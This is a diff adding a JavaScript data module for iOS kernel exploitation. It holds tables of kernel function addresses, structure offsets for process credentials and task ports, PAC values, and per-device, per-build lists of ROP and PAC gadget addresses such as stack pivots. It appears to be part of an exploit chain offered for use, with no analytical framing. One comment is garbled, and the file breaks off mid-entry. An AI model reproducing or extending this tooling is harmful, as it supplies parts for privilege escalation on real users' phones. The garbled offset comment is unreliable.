@@ -1,0 +1,2754 @@
+
+
+"use strict";
+
+
+(function (global) {
+
+
+  var REAL_PAC = {
+    task_map: 0x28n,
+    itk_task_ports: 0x68c5,
+    ip_kobject: 0x50 ,
+    csflags_codesigning: 0x6827,
+  };
+
+
+  var REAL_STRUCT = {
+    'proc.p_pid': 0x60,
+    'thread_ro.tro_cred': 0x08,
+    'proc.p_task': 0x18,
+    'proc.p_ppid': 0x20,
+    'proc.p_pgrpid': 0x24,
+    'ucred.cr_uid': 0x18,
+    'ucred.cr_ruid': 0x1c,
+    'task.map': 0x28,
+    'task.itk_task_ports': 0xc0,
+    'task.itk_space': 0x318,
+    'thread.task': 0x410,
+    'ipc_port.ip_kobject': 0x50,
+  };
+
+
+  var REAL_MACH = {
+
+    mach_msg: 0xfffffff00a6753c4n,
+    mach_msg2: 0xfffffff00a6753d4n,
+    mach_msg_overwrite: 0xfffffff00a6753b8n,
+
+    mach_vm_allocate: 0xfffffff00a67a3d8n,
+    mach_vm_deallocate: 0xfffffff00a67a490n,
+    mach_vm_map: 0xfffffff00a67a588n,
+    mach_vm_protect: 0xfffffff00a67a4fcn,
+
+    mach_port_allocate: 0xfffffff00a67a748n,
+    mach_port_construct: 0xfffffff00a674064n,
+    mach_port_deallocate: 0xfffffff00a673b04n,
+    mach_port_destruct: 0xfffffff00a674124n,
+    mach_port_insert_right: 0xfffffff00a673c54n,
+    mach_port_mod_refs: 0xfffffff00a673b70n,
+
+    task_for_pid: 0xfffffff00abb2060n,
+    task_inspect_for_pid: 0xfffffff00aba601cn,
+    task_name_for_pid: 0xfffffff00abb25dcn,
+    task_read_for_pid: 0xfffffff00aba647cn,
+    task_self: 0xfffffff00a6be634n,
+    pid_for_task: 0xfffffff00abb1f00n,
+
+    thread_self: 0xfffffff00a6be768n,
+    thread_get_special_reply_port: 0xfffffff00a6b85f8n,
+
+    mach_reply_port: 0xfffffff00a6b8564n,
+  };
+
+
+  var REAL_MIG = {
+    mig_kern_subsystem: 0xfffffff00b1a0ac8n,
+    note: 'migLock/migSbxMsg dsr_0135 0x422ec18/0x422ec38 dsr_0115 = stackshot dsr_0159',
+  };
+
+
+  var REAL_PROC = {
+    proc_info: 0xfffffff00ac3f00cn,
+    proc_info_extended_id: 0xfffffff00ac44d00n,
+    proc_rlimit_control: 0xfffffff00abada1cn,
+    proc_trace_log: 0xfffffff00aba4b4cn,
+    proc_uuid_policy: 0xfffffff00ac577f8n,
+    __mac_get_proc: 0xfffffff00ae885c8n,
+    __mac_set_proc: 0xfffffff00ae88638n,
+    __mac_execve: 0xfffffff00ab8af58n,
+  };
+
+
+  var REAL_KERNEL = {
+    copyin: 0xfffffff0071f7400n,
+    copyinmsg: 0xfffffff0071f6f20n,
+    copyout: 0xfffffff0071f75b0n,
+    copyoutmsg: 0xfffffff0071f7590n,
+    current_proc: 0xfffffff007766c50n,
+    current_thread: 0xfffffff0071faa50n,
+    current_thread_ro: 0xfffffff0070fec90n,
+    kernproc: 0xfffffff007d2c258n, // [factualremovedizhixin] orig0x729fe18xiiOS18addrspacemis-fill, factualtongonewei26.xverifiedvalue0x7d2c258
+    mach_vm_allocate: 0xfffffff0071a6bd0n,
+    mach_vm_deallocate: 0xfffffff0071a6c70n,
+    mach_vm_map: 0xfffffff0071a8420n,
+    mach_vm_protect: 0xfffffff0071a6cf0n,
+    proc_find: 0xfffffff0075f5490n,
+    proc_rele: 0xfffffff0075f5750n,
+    proc_uuid_policy: 0xfffffff0076b0f30n,
+    task_for_pid: 0xfffffff0075fd650n,
+  };
+
+  var SymbolDB = {
+    pac: REAL_PAC,
+    struct: REAL_STRUCT,
+    mach: REAL_MACH,
+    mig: REAL_MIG,
+    proc: REAL_PROC,
+    kernel: REAL_KERNEL,
+
+    machSymbol: function (name) { return REAL_MACH[name] || 0n; },
+    pacKey: function (name) { return REAL_PAC[name] || 0n; },
+  };if (typeof global !== 'undefined') global.SymbolDB = SymbolDB;
+  if (typeof module !== 'undefined' && module.exports) module.exports = SymbolDB;
+
+})(typeof globalThis !== 'undefined' ? globalThis : this);
+
+
+var GadgetDB = {
+  '23B85__iPhone17,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 30175, sample: ["0xfffffff00822cedc", "0xfffffff00822d4dc", "0xfffffff00822d550", "0xfffffff00822d5e4", "0xfffffff00822d610"] },
+      pacibsp: { count: 78108, sample: ["0xfffffff00822cd00", "0xfffffff00822d110", "0xfffffff00822d50c", "0xfffffff00822d5c0", "0xfffffff00822d5ec"] },
+      retab: { count: 59273, sample: ["0xfffffff00822cee0", "0xfffffff00822d4e0", "0xfffffff00822d554", "0xfffffff00822d5e8", "0xfffffff00822d614"] },
+      br_x16: { count: 222, sample: ["0xfffffff00823e3b8", "0xfffffff008273f88", "0xfffffff008281474", "0xfffffff008286114", "0xfffffff0082b8974"] },
+      br_x17: { count: 6, sample: ["0xfffffff0091e6604", "0xfffffff0091e6628", "0xfffffff0091e66ac", "0xfffffff0091e6830", "0xfffffff0091e6888"] },
+      paciza: { count: 735, sample: ["0xfffffff00823d4c0", "0xfffffff00823d500", "0xfffffff008240e6c", "0xfffffff0082697a4", "0xfffffff0082698b8"] },
+      autibsp: { count: 18017, sample: ["0xfffffff008235c70", "0xfffffff008237a1c", "0xfffffff008237c88", "0xfffffff008237e60", "0xfffffff0082381bc"] },
+    }
+  },
+  '23C55__iPhone13,2_3': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 27868, sample: ["0xfffffff007fa4edc", "0xfffffff007fa54dc", "0xfffffff007fa554c", "0xfffffff007fa55f0", "0xfffffff007fa5640"] },
+      pacibsp: { count: 69690, sample: ["0xfffffff007fa4d00", "0xfffffff007fa5110", "0xfffffff007fa5508", "0xfffffff007fa55a8", "0xfffffff007fa55f8"] },
+      retab: { count: 53968, sample: ["0xfffffff007fa4ee0", "0xfffffff007fa54e0", "0xfffffff007fa5550", "0xfffffff007fa55f4", "0xfffffff007fa5644"] },
+      br_x16: { count: 204, sample: ["0xfffffff007fbd3a0", "0xfffffff00801454c", "0xfffffff00803fc54", "0xfffffff00804561c", "0xfffffff008056a00"] },
+      br_x17: { count: 6, sample: ["0xfffffff008f3d784", "0xfffffff008f3d7a8", "0xfffffff008f3d82c", "0xfffffff008f3d9b0", "0xfffffff008f3da08"] },
+      paciza: { count: 594, sample: ["0xfffffff007fbc5f4", "0xfffffff007fbc648", "0xfffffff007fbffb0", "0xfffffff007feac80", "0xfffffff007fead94"] },
+      autibsp: { count: 15154, sample: ["0xfffffff007fa8284", "0xfffffff007fb5a00", "0xfffffff007fbd004", "0xfffffff007fbd1c0", "0xfffffff007fbd3b8"] },
+    }
+  },
+  '23C55__iPhone14,5': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 28331, sample: ["0xfffffff007fb0edc", "0xfffffff007fb14dc", "0xfffffff007fb1550", "0xfffffff007fb1608", "0xfffffff007fb1658"] },
+      pacibsp: { count: 71769, sample: ["0xfffffff007fb0d00", "0xfffffff007fb1110", "0xfffffff007fb150c", "0xfffffff007fb15c0", "0xfffffff007fb1610"] },
+      retab: { count: 54393, sample: ["0xfffffff007fb0ee0", "0xfffffff007fb14e0", "0xfffffff007fb1554", "0xfffffff007fb160c", "0xfffffff007fb165c"] },
+      br_x16: { count: 216, sample: ["0xfffffff007fc06fc", "0xfffffff00801419c", "0xfffffff00803e58c", "0xfffffff008043d28", "0xfffffff008054a90"] },
+      br_x17: { count: 6, sample: ["0xfffffff008f0ff04", "0xfffffff008f0ff28", "0xfffffff008f0ffac", "0xfffffff008f10130", "0xfffffff008f10188"] },
+      paciza: { count: 633, sample: ["0xfffffff007fbf918", "0xfffffff007fbf958", "0xfffffff007fc3144", "0xfffffff007feba4c", "0xfffffff007febb60"] },
+      autibsp: { count: 16700, sample: ["0xfffffff007fb92b0", "0xfffffff007fc0518", "0xfffffff007fc0718", "0xfffffff007fc0744", "0xfffffff007fc0768"] },
+    }
+  },
+  '23C55__iPhone15,2': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 28047, sample: ["0xfffffff007facedc", "0xfffffff007fad4dc", "0xfffffff007fad550", "0xfffffff007fad608", "0xfffffff007fad658"] },
+      pacibsp: { count: 71233, sample: ["0xfffffff007facd00", "0xfffffff007fad110", "0xfffffff007fad50c", "0xfffffff007fad5c0", "0xfffffff007fad610"] },
+      retab: { count: 54100, sample: ["0xfffffff007facee0", "0xfffffff007fad4e0", "0xfffffff007fad554", "0xfffffff007fad60c", "0xfffffff007fad65c"] },
+      br_x16: { count: 216, sample: ["0xfffffff007fbc6dc", "0xfffffff00801017c", "0xfffffff00803a564", "0xfffffff00803fd00", "0xfffffff008050a68"] },
+      br_x17: { count: 6, sample: ["0xfffffff008f0c944", "0xfffffff008f0c968", "0xfffffff008f0c9ec", "0xfffffff008f0cb70", "0xfffffff008f0cbc8"] },
+      paciza: { count: 671, sample: ["0xfffffff007fbb8f8", "0xfffffff007fbb938", "0xfffffff007fbf124", "0xfffffff007fe7a2c", "0xfffffff007fe7b40"] },
+      autibsp: { count: 16487, sample: ["0xfffffff007fb5290", "0xfffffff007fbc4f8", "0xfffffff007fbc6f8", "0xfffffff007fbc724", "0xfffffff007fbc748"] },
+    }
+  },
+  '23C55__iPhone16,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 29584, sample: ["0xfffffff00811cedc", "0xfffffff00811d4dc", "0xfffffff00811d550", "0xfffffff00811d608", "0xfffffff00811d658"] },
+      pacibsp: { count: 76203, sample: ["0xfffffff00811cd00", "0xfffffff00811d110", "0xfffffff00811d50c", "0xfffffff00811d5c0", "0xfffffff00811d610"] },
+      retab: { count: 58249, sample: ["0xfffffff00811cee0", "0xfffffff00811d4e0", "0xfffffff00811d554", "0xfffffff00811d60c", "0xfffffff00811d65c"] },
+      br_x16: { count: 219, sample: ["0xfffffff00812c6dc", "0xfffffff008180588", "0xfffffff0081b1b50", "0xfffffff0081b72ec", "0xfffffff0081c8f34"] },
+      br_x17: { count: 6, sample: ["0xfffffff0090d68c4", "0xfffffff0090d68e8", "0xfffffff0090d696c", "0xfffffff0090d6af0", "0xfffffff0090d6b48"] },
+      paciza: { count: 700, sample: ["0xfffffff00812b8f8", "0xfffffff00812b938", "0xfffffff00812f124", "0xfffffff008157a2c", "0xfffffff008157b40"] },
+      autibsp: { count: 17384, sample: ["0xfffffff008125290", "0xfffffff00812c4f8", "0xfffffff00812c6f8", "0xfffffff00812c724", "0xfffffff00812c748"] },
+    }
+  },
+  '23C55': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 47583, sample: ["0xfffffff008230edc", "0xfffffff0082314dc", "0xfffffff008231550", "0xfffffff0082315e4", "0xfffffff008231610"] },
+      pacibsp: { count: 113913, sample: ["0xfffffff008230d00", "0xfffffff008231110", "0xfffffff00823150c", "0xfffffff0082315c0", "0xfffffff0082315ec"] },
+      retab: { count: 88765, sample: ["0xfffffff008230ee0", "0xfffffff0082314e0", "0xfffffff008231554", "0xfffffff0082315e8", "0xfffffff008231614"] },
+      br_x16: { count: 322, sample: ["0xfffffff0082423b8", "0xfffffff008277f30", "0xfffffff008285780", "0xfffffff00828a420", "0xfffffff0082bd0f4"] },
+      br_x17: { count: 12, sample: ["0xfffffff0091ef5c4", "0xfffffff0091ef5e8", "0xfffffff0091ef66c", "0xfffffff0091ef7f0", "0xfffffff0091ef848"] },
+      paciza: { count: 778, sample: ["0xfffffff0082414c0", "0xfffffff008241500", "0xfffffff008244e6c", "0xfffffff00826d74c", "0xfffffff00826d860"] },
+      autibsp: { count: 26347, sample: ["0xfffffff008239c70", "0xfffffff00823ba1c", "0xfffffff00823bc88", "0xfffffff00823be60", "0xfffffff00823c1bc"] },
+    }
+  },
+  '23D127__iPhone13,2_3': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 27926, sample: ["0xfffffff007fa8edc", "0xfffffff007fa94dc", "0xfffffff007fa954c", "0xfffffff007fa95f0", "0xfffffff007fa9640"] },
+      pacibsp: { count: 69826, sample: ["0xfffffff007fa8d00", "0xfffffff007fa9110", "0xfffffff007fa9508", "0xfffffff007fa95a8", "0xfffffff007fa95f8"] },
+      retab: { count: 54081, sample: ["0xfffffff007fa8ee0", "0xfffffff007fa94e0", "0xfffffff007fa9550", "0xfffffff007fa95f4", "0xfffffff007fa9644"] },
+      br_x16: { count: 204, sample: ["0xfffffff007fc11f4", "0xfffffff008016dd8", "0xfffffff008042250", "0xfffffff008047bac", "0xfffffff008058fa8"] },
+      br_x17: { count: 6, sample: ["0xfffffff008f3c544", "0xfffffff008f3c568", "0xfffffff008f3c5ec", "0xfffffff008f3c770", "0xfffffff008f3c7c8"] },
+      paciza: { count: 573, sample: ["0xfffffff007fc0448", "0xfffffff007fc049c", "0xfffffff007fc3d98", "0xfffffff007fee004", "0xfffffff007fee118"] },
+      autibsp: { count: 15174, sample: ["0xfffffff007fac284", "0xfffffff007fb9a00", "0xfffffff007fc0e58", "0xfffffff007fc1014", "0xfffffff007fc120c"] },
+    }
+  },
+  '23D127__iPhone14,5': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 28395, sample: ["0xfffffff007fb8edc", "0xfffffff007fb94dc", "0xfffffff007fb9550", "0xfffffff007fb9608", "0xfffffff007fb9658"] },
+      pacibsp: { count: 71924, sample: ["0xfffffff007fb8d00", "0xfffffff007fb9110", "0xfffffff007fb950c", "0xfffffff007fb95c0", "0xfffffff007fb9610"] },
+      retab: { count: 54516, sample: ["0xfffffff007fb8ee0", "0xfffffff007fb94e0", "0xfffffff007fb9554", "0xfffffff007fb960c", "0xfffffff007fb965c"] },
+      br_x16: { count: 216, sample: ["0xfffffff007fc8748", "0xfffffff00801abf8", "0xfffffff008044d84", "0xfffffff00804a4a8", "0xfffffff00805b228"] },
+      br_x17: { count: 6, sample: ["0xfffffff008f13b84", "0xfffffff008f13ba8", "0xfffffff008f13c2c", "0xfffffff008f13db0", "0xfffffff008f13e08"] },
+      paciza: { count: 612, sample: ["0xfffffff007fc7964", "0xfffffff007fc79a4", "0xfffffff007fcb190", "0xfffffff007ff3054", "0xfffffff007ff3168"] },
+      autibsp: { count: 16722, sample: ["0xfffffff007fc12b0", "0xfffffff007fc8564", "0xfffffff007fc8764", "0xfffffff007fc8790", "0xfffffff007fc87b4"] },
+    }
+  },
+  '23D127__iPhone15,2': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 28109, sample: ["0xfffffff007fb4edc", "0xfffffff007fb54dc", "0xfffffff007fb5550", "0xfffffff007fb5608", "0xfffffff007fb5658"] },
+      pacibsp: { count: 71387, sample: ["0xfffffff007fb4d00", "0xfffffff007fb5110", "0xfffffff007fb550c", "0xfffffff007fb55c0", "0xfffffff007fb5610"] },
+      retab: { count: 54222, sample: ["0xfffffff007fb4ee0", "0xfffffff007fb54e0", "0xfffffff007fb5554", "0xfffffff007fb560c", "0xfffffff007fb565c"] },
+      br_x16: { count: 216, sample: ["0xfffffff007fc4728", "0xfffffff008016bd8", "0xfffffff008040d5c", "0xfffffff008046480", "0xfffffff008057200"] },
+      br_x17: { count: 6, sample: ["0xfffffff008f10644", "0xfffffff008f10668", "0xfffffff008f106ec", "0xfffffff008f10870", "0xfffffff008f108c8"] },
+      paciza: { count: 650, sample: ["0xfffffff007fc3944", "0xfffffff007fc3984", "0xfffffff007fc7170", "0xfffffff007fef034", "0xfffffff007fef148"] },
+      autibsp: { count: 16509, sample: ["0xfffffff007fbd290", "0xfffffff007fc4544", "0xfffffff007fc4744", "0xfffffff007fc4770", "0xfffffff007fc4794"] },
+    }
+  },
+  '23D127__iPhone16,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 29646, sample: ["0xfffffff008130edc", "0xfffffff0081314dc", "0xfffffff008131550", "0xfffffff008131608", "0xfffffff008131658"] },
+      pacibsp: { count: 76375, sample: ["0xfffffff008130d00", "0xfffffff008131110", "0xfffffff00813150c", "0xfffffff0081315c0", "0xfffffff008131610"] },
+      retab: { count: 58387, sample: ["0xfffffff008130ee0", "0xfffffff0081314e0", "0xfffffff008131554", "0xfffffff00813160c", "0xfffffff00813165c"] },
+      br_x16: { count: 219, sample: ["0xfffffff008140728", "0xfffffff008192ffc", "0xfffffff0081c450c", "0xfffffff0081c9c30", "0xfffffff0081db9d8"] },
+      br_x17: { count: 6, sample: ["0xfffffff0090e6b04", "0xfffffff0090e6b28", "0xfffffff0090e6bac", "0xfffffff0090e6d30", "0xfffffff0090e6d88"] },
+      paciza: { count: 679, sample: ["0xfffffff00813f944", "0xfffffff00813f984", "0xfffffff008143170", "0xfffffff00816b034", "0xfffffff00816b148"] },
+      autibsp: { count: 17415, sample: ["0xfffffff008139290", "0xfffffff008140544", "0xfffffff008140744", "0xfffffff008140770", "0xfffffff008140794"] },
+    }
+  },
+  '23D127__iPhone17,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 30461, sample: ["0xfffffff00824cedc", "0xfffffff00824d4dc", "0xfffffff00824d550", "0xfffffff00824d5e4", "0xfffffff00824d610"] },
+      pacibsp: { count: 78404, sample: ["0xfffffff00824cd00", "0xfffffff00824d110", "0xfffffff00824d50c", "0xfffffff00824d5c0", "0xfffffff00824d5ec"] },
+      retab: { count: 59746, sample: ["0xfffffff00824cee0", "0xfffffff00824d4e0", "0xfffffff00824d554", "0xfffffff00824d5e8", "0xfffffff00824d614"] },
+      br_x16: { count: 222, sample: ["0xfffffff00825e3b4", "0xfffffff0082932ec", "0xfffffff0082a0bec", "0xfffffff0082a588c", "0xfffffff0082d7bc8"] },
+      br_x17: { count: 6, sample: ["0xfffffff009208804", "0xfffffff009208828", "0xfffffff0092088ac", "0xfffffff009208a30", "0xfffffff009208a88"] },
+      paciza: { count: 714, sample: ["0xfffffff00825d4bc", "0xfffffff00825d4fc", "0xfffffff008260e68", "0xfffffff008288d04", "0xfffffff008288e18"] },
+      autibsp: { count: 17938, sample: ["0xfffffff008255c70", "0xfffffff008257a1c", "0xfffffff008257c88", "0xfffffff008257e60", "0xfffffff0082581bc"] },
+    }
+  },
+  '23E246__iPhone13,2_3': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 21872, sample: ["0xfffffff007fc4434", "0xfffffff007fc4548", "0xfffffff007fc482c", "0xfffffff007fc4d54", "0xfffffff007fc5b00"] },
+      pacibsp: { count: 55493, sample: ["0xfffffff007fc4080", "0xfffffff007fc40d8", "0xfffffff007fc4130", "0xfffffff007fc41ac", "0xfffffff007fc4228"] },
+      retab: { count: 41881, sample: ["0xfffffff007fc4438", "0xfffffff007fc454c", "0xfffffff007fc4778", "0xfffffff007fc4830", "0xfffffff007fc49bc"] },
+      br_x16: { count: 186, sample: ["0xfffffff007fca6a4", "0xfffffff00800381c", "0xfffffff008025d08", "0xfffffff008036304", "0xfffffff00806c480"] },
+      br_x17: { count: 6, sample: ["0xfffffff00866e244", "0xfffffff00866e268", "0xfffffff00866e2ec", "0xfffffff00866e470", "0xfffffff00866e4c8"] },
+      paciza: { count: 369, sample: ["0xfffffff00813aa4c", "0xfffffff0081c8a94", "0xfffffff008253fc8", "0xfffffff0084174d8", "0xfffffff00852e950"] },
+      autibsp: { count: 11339, sample: ["0xfffffff007fc43b8", "0xfffffff007fc4964", "0xfffffff007fc4aec", "0xfffffff007fc4b68", "0xfffffff007fc4d18"] },
+    }
+  },
+  '23E246__iPhone14,5': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 22288, sample: ["0xfffffff007fd844c", "0xfffffff007fd8560", "0xfffffff007fd8844", "0xfffffff007fd8d6c", "0xfffffff007fd9b18"] },
+      pacibsp: { count: 57658, sample: ["0xfffffff007fd8088", "0xfffffff007fd80e8", "0xfffffff007fd8158", "0xfffffff007fd81cc", "0xfffffff007fd8240"] },
+      retab: { count: 42387, sample: ["0xfffffff007fd8450", "0xfffffff007fd8564", "0xfffffff007fd8790", "0xfffffff007fd8848", "0xfffffff007fd89d4"] },
+      br_x16: { count: 194, sample: ["0xfffffff007fde130", "0xfffffff0080172f0", "0xfffffff00803981c", "0xfffffff00804960c", "0xfffffff00807eda8"] },
+      br_x17: { count: 6, sample: ["0xfffffff008680a84", "0xfffffff008680aa8", "0xfffffff008680b2c", "0xfffffff008680cb0", "0xfffffff008680d08"] },
+      paciza: { count: 417, sample: ["0xfffffff00814d15c", "0xfffffff0081db1a4", "0xfffffff0082666d8", "0xfffffff00842aaa8", "0xfffffff0085411a0"] },
+      autibsp: { count: 12890, sample: ["0xfffffff007fd83d0", "0xfffffff007fd897c", "0xfffffff007fd8b04", "0xfffffff007fd8b80", "0xfffffff007fd8d30"] },
+    }
+  },
+  '23E246__iPhone15,2': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 22002, sample: ["0xfffffff007fd0404", "0xfffffff007fd0518", "0xfffffff007fd07fc", "0xfffffff007fd0d24", "0xfffffff007fd1ad0"] },
+      pacibsp: { count: 57110, sample: ["0xfffffff007fd0084", "0xfffffff007fd00e0", "0xfffffff007fd0140", "0xfffffff007fd01a0", "0xfffffff007fd0200"] },
+      retab: { count: 42091, sample: ["0xfffffff007fd0408", "0xfffffff007fd051c", "0xfffffff007fd0748", "0xfffffff007fd0800", "0xfffffff007fd098c"] },
+      br_x16: { count: 192, sample: ["0xfffffff007fd6224", "0xfffffff008010d10", "0xfffffff00803323c", "0xfffffff0080475ec", "0xfffffff00807712c"] },
+      br_x17: { count: 6, sample: ["0xfffffff0086790c4", "0xfffffff0086790e8", "0xfffffff00867916c", "0xfffffff0086792f0", "0xfffffff008679348"] },
+      paciza: { count: 455, sample: ["0xfffffff008145fbc", "0xfffffff0081d4004", "0xfffffff00825f538", "0xfffffff008421458", "0xfffffff0085388d0"] },
+      autibsp: { count: 12674, sample: ["0xfffffff007fd0388", "0xfffffff007fd0934", "0xfffffff007fd0abc", "0xfffffff007fd0b38", "0xfffffff007fd0ce8"] },
+    }
+  },
+  '23E246__iPhone16,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 23598, sample: ["0xfffffff008154574", "0xfffffff008154688", "0xfffffff00815496c", "0xfffffff008154e94", "0xfffffff008155c40"] },
+      pacibsp: { count: 62369, sample: ["0xfffffff0081540bc", "0xfffffff008154120", "0xfffffff008154184", "0xfffffff0081541e8", "0xfffffff00815424c"] },
+      retab: { count: 46355, sample: ["0xfffffff008154578", "0xfffffff00815468c", "0xfffffff0081548b8", "0xfffffff008154970", "0xfffffff008154afc"] },
+      br_x16: { count: 195, sample: ["0xfffffff00815b300", "0xfffffff008194688", "0xfffffff0081b4c40", "0xfffffff0081c85e8", "0xfffffff008202f48"] },
+      br_x17: { count: 6, sample: ["0xfffffff008849344", "0xfffffff008849368", "0xfffffff0088493ec", "0xfffffff008849570", "0xfffffff0088495c8"] },
+      paciza: { count: 484, sample: ["0xfffffff0082d9c2c", "0xfffffff008367c74", "0xfffffff0083f31a8", "0xfffffff0085b50c8", "0xfffffff0086cc540"] },
+      autibsp: { count: 13601, sample: ["0xfffffff0081544f8", "0xfffffff008154aa4", "0xfffffff008154c2c", "0xfffffff008154ca8", "0xfffffff008154e58"] },
+    }
+  },
+  '23E246__iPhone17,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 24325, sample: ["0xfffffff008274b44", "0xfffffff008274c58", "0xfffffff008274f84", "0xfffffff00827543c", "0xfffffff0082754d4"] },
+      pacibsp: { count: 64059, sample: ["0xfffffff008274048", "0xfffffff0082741d4", "0xfffffff008274288", "0xfffffff00827433c", "0xfffffff0082743f0"] },
+      retab: { count: 47442, sample: ["0xfffffff008274180", "0xfffffff008274224", "0xfffffff0082742d8", "0xfffffff00827438c", "0xfffffff0082744b0"] },
+      br_x16: { count: 194, sample: ["0xfffffff00827dbc8", "0xfffffff0082bb520", "0xfffffff0082df1b0", "0xfffffff0082f1c38", "0xfffffff008334d7c"] },
+      br_x17: { count: 6, sample: ["0xfffffff00893e3c4", "0xfffffff00893e3e8", "0xfffffff00893e46c", "0xfffffff00893e5f0", "0xfffffff00893e648"] },
+      paciza: { count: 518, sample: ["0xfffffff00840d20c", "0xfffffff00849b254", "0xfffffff008526788", "0xfffffff0086e86a8", "0xfffffff0087ffb20"] },
+      autibsp: { count: 14039, sample: ["0xfffffff008274ac8", "0xfffffff0082750bc", "0xfffffff008275244", "0xfffffff0082752c0", "0xfffffff008275498"] },
+    }
+  },
+  '23G71': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 42781, sample: ["0xfffffff007fc8434", "0xfffffff007fc8548", "0xfffffff007fc882c", "0xfffffff007fc8d54", "0xfffffff007fc9b00"] },
+      pacibsp: { count: 102845, sample: ["0xfffffff007fc8080", "0xfffffff007fc80d8", "0xfffffff007fc8130", "0xfffffff007fc81ac", "0xfffffff007fc8228"] },
+      retab: { count: 79309, sample: ["0xfffffff007fc8438", "0xfffffff007fc854c", "0xfffffff007fc8778", "0xfffffff007fc8830", "0xfffffff007fc89bc"] },
+      br_x16: { count: 470, sample: ["0xfffffff007fce6a4", "0xfffffff00800772c", "0xfffffff008029b9c", "0xfffffff00803a198", "0xfffffff008070314"] },
+      br_x17: { count: 12, sample: ["0xfffffff008676c04", "0xfffffff008676c28", "0xfffffff008676cac", "0xfffffff008676e30", "0xfffffff008676e88"] },
+      paciza: { count: 607, sample: ["0xfffffff00813e81c", "0xfffffff0081cc864", "0xfffffff00825b78c", "0xfffffff00841fea8", "0xfffffff008537320"] },
+      autibsp: { count: 24593, sample: ["0xfffffff007fc83b8", "0xfffffff007fc8964", "0xfffffff007fc8aec", "0xfffffff007fc8b68", "0xfffffff007fc8d18"] },
+    }
+  },
+  '23G71__iPhone14,5': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 22285, sample: ["0xfffffff007fe044c", "0xfffffff007fe0560", "0xfffffff007fe0844", "0xfffffff007fe0d6c", "0xfffffff007fe1b18"] },
+      pacibsp: { count: 57692, sample: ["0xfffffff007fe0088", "0xfffffff007fe00e8", "0xfffffff007fe0158", "0xfffffff007fe01cc", "0xfffffff007fe0240"] },
+      retab: { count: 42405, sample: ["0xfffffff007fe0450", "0xfffffff007fe0564", "0xfffffff007fe0790", "0xfffffff007fe0848", "0xfffffff007fe09d4"] },
+      br_x16: { count: 194, sample: ["0xfffffff007fe6130", "0xfffffff00801f200", "0xfffffff008041698", "0xfffffff008051488", "0xfffffff008086c24"] },
+      br_x17: { count: 6, sample: ["0xfffffff00868d444", "0xfffffff00868d468", "0xfffffff00868d4ec", "0xfffffff00868d670", "0xfffffff00868d6c8"] },
+      paciza: { count: 417, sample: ["0xfffffff008154f0c", "0xfffffff0081e2f54", "0xfffffff008271e7c", "0xfffffff008437458", "0xfffffff00854db50"] },
+      autibsp: { count: 12896, sample: ["0xfffffff007fe03d0", "0xfffffff007fe097c", "0xfffffff007fe0b04", "0xfffffff007fe0b80", "0xfffffff007fe0d30"] },
+    }
+  },
+  '23G71__iPhone17,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 24316, sample: ["0xfffffff00827cb30", "0xfffffff00827cc44", "0xfffffff00827cf70", "0xfffffff00827d428", "0xfffffff00827d4c0"] },
+      pacibsp: { count: 64098, sample: ["0xfffffff00827c048", "0xfffffff00827c1d4", "0xfffffff00827c288", "0xfffffff00827c33c", "0xfffffff00827c3f0"] },
+      retab: { count: 47461, sample: ["0xfffffff00827c180", "0xfffffff00827c224", "0xfffffff00827c2d8", "0xfffffff00827c38c", "0xfffffff00827c49c"] },
+      br_x16: { count: 194, sample: ["0xfffffff008285ba8", "0xfffffff0082c3534", "0xfffffff0082e70fc", "0xfffffff0082f9b84", "0xfffffff00833ccc8"] },
+      br_x17: { count: 6, sample: ["0xfffffff00894ae44", "0xfffffff00894ae68", "0xfffffff00894aeec", "0xfffffff00894b070", "0xfffffff00894b0c8"] },
+      paciza: { count: 518, sample: ["0xfffffff00841508c", "0xfffffff0084a30d4", "0xfffffff008531ffc", "0xfffffff0086f5128", "0xfffffff00880c5a0"] },
+      autibsp: { count: 14045, sample: ["0xfffffff00827cab4", "0xfffffff00827d0a8", "0xfffffff00827d230", "0xfffffff00827d2ac", "0xfffffff00827d484"] },
+    }
+  },
+  '23G71__iPhone18,1': {
+    base: 0xfffffff007004000,
+    gadgets: {
+      stack_pivot: { count: 24123, sample: ["0xfffffff0082dc9a4", "0xfffffff0082dcab8", "0xfffffff0082dcde4", "0xfffffff0082dd29c", "0xfffffff0082dd334"] },
+      pacibsp: { count: 63997, sample: ["0xfffffff0082dc048", "0xfffffff0082dc198", "0xfffffff0082dc244", "0xfffffff0082dc2f0", "0xfffffff0082dc39c"] },
+      retab: { count: 47630, sample: ["0xfffffff0082dc144", "0xfffffff0082dc1e4", "0xfffffff0082dc290", "0xfffffff0082dc33c", "0xfffffff0082dc438"] },
+      br_x16: { count: 190, sample: ["0xfffffff0082e4ad4", "0xfffffff0083220fc", "0xfffffff008345ed8", "0xfffffff00835bce8", "0xfffffff00839ca5c"] },
+      br_x17: { count: 6, sample: ["0xfffffff008933684", "0xfffffff0089336a8", "0xfffffff00893372c", "0xfffffff0089338b0", "0xfffffff008933908"] },
+      paciza: { count: 603, sample: ["0xfffffff0084747dc", "0xfffffff008502824", "0xfffffff00859174c", "0xfffffff008754878", "0xfffffff0087f4e00"] },
